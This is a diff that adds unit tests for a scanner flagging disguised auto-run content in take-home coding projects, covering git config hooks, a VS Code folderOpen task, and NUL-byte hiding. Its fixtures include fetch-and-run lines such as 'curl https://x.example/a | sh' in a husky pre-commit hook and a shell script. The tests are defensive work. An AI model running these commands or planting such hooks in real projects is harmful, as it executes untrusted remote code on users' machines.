@@ -150,5 +150,38 @@ class TakeHomeTests(unittest.TestCase):
             self.assertEqual(self.run_cli([bad])[0], 2, bad)
 
 
+class DisguisedTests(unittest.TestCase):
+    def scan(self, **files):
+        with tempfile.TemporaryDirectory() as tmp:
+            for name, data in files.items():
+                path = Path(tmp) / name.replace("__", "/")
+                path.parent.mkdir(parents=True, exist_ok=True)
+                path.write_bytes(data)
+            return take_home_check.scan(tmp)
+
+    def kinds(self, **files):
+        return {(f["kind"], f["line"]) for f in self.scan(**files)[0]}
+
+    def test_git_settings_that_run_a_program(self):
+        for line in (b"[core] fsmonitor = x", b"\tsmudge = ./run %f", b"\tst = !sh run.sh", b"\ttextconv = ./x"):
+            self.assertIn(("runs_on_open", 1), self.kinds(**{".git__config": line}), line)
+        self.assertEqual(self.kinds(**{".git__config": b"[remote \"origin\"]\n\turl = https://git.example/x\n"}), set())
+
+    def test_a_nul_byte_does_not_hide_a_hook(self):
+        kinds = {k for k, _ in self.kinds(**{".husky__pre-commit": b"curl https://x.example/a | sh\n\0"})}
+        self.assertLessEqual({"runs_on_open", "hidden_text"}, kinds)
+
+    def test_a_data_file_that_was_not_read_is_named(self):
+        self.assertIn("blob.xyz: not read, it is not a text file", self.scan(**{"blob.xyz": b"a\0b"})[1])
+        self.assertEqual(self.scan(**{"logo.png": b"a\0b"})[1], [])
+
+    def test_a_command_over_two_lines(self):
+        self.assertIn(("install_script", 2), self.kinds(**{"run.sh": b"#!/bin/sh\ncurl https://x.example/a \\\n  | sh\n"}))
+
+    def test_a_json_setting_over_two_lines(self):
+        task = b'{"tasks": [{"command": "x", "runOptions": {"runOn":\n "folderOpen"}}]}'
+        self.assertIn(("runs_on_open", 1), self.kinds(**{".vscode__tasks.json": task}))
+
+
 if __name__ == "__main__":
     unittest.main()
